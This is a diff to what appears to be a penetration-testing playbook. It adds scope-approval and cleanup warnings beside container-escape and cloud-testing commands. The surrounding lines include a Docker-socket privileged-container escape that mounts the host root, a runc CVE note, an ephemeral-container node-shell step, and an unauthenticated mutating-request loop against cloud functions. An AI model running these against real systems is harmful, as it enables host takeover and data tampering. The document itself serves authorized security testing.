@@ -700,6 +700,11 @@ curl -s "http://$TARGET:2379/v3/kv/range" -H 'Content-Type: application/json' \
 curl -s --unix-socket /var/run/docker.sock http://localhost/v1.41/containers/json
 
 # Privileged container bind-mounting host root → read host filesystem (proof of escape):
+```
+
+> **⚠ Caution — resource-creating:** `containers/create` + `start` writes a new privileged container to the target host (mounts host `/`). Run ONLY with explicit written scope approval. Remove the artifact immediately after proof: `curl --unix-socket /var/run/docker.sock -X DELETE "http://localhost/v1.41/containers/poc?force=1"`.
+
+```bash
 curl -s --unix-socket /var/run/docker.sock -H 'Content-Type: application/json' \
   -X POST "http://localhost/v1.41/containers/create?name=poc" \
   -d '{"Image":"alpine","Cmd":["cat","/host/etc/hostname"],
@@ -714,6 +719,8 @@ Container-escape CVEs — gate on confirmed runc version before claiming:
 - **CVE-2019-5736:** overwrite `/proc/self/exe` from inside a container → host root on next runc invocation.
 
 **EphemeralContainers node-shell (post-token)**
+
+> **⚠ Caution — irreversible workload mutation:** This PATCH permanently modifies a running production pod (ephemeral containers cannot be removed until pod restart) and can affect scheduling/restart behavior. Run ONLY under explicit written scope approval.
 
 ```bash
 # With pods/ephemeralcontainers RBAC verb:
@@ -759,6 +766,11 @@ echo "$TOKEN" | cut -d. -f2 | tr '_-' '/+' | base64 -d 2>/dev/null | python3 -m 
 # Discover PROJECT_ID from JS bundles, API error bodies, or gcf-sources-* bucket names.
 
 # Test all HTTP methods without auth (200/201/204 on DELETE/PUT/POST = critical):
+```
+
+> **⚠ Note:** POST/PUT/DELETE invoke the function's business logic and may mutate or delete data. Verify the function's documented interface before sending mutating verbs; prefer GET/OPTIONS for blind probing.
+
+```bash
 for METHOD in GET POST PUT DELETE; do
   CODE=$(curl -s -o /tmp/cf_out -w "%{http_code}" -X "$METHOD" \
     -H 'Content-Type: application/json' -d '{"test":"test"}' \
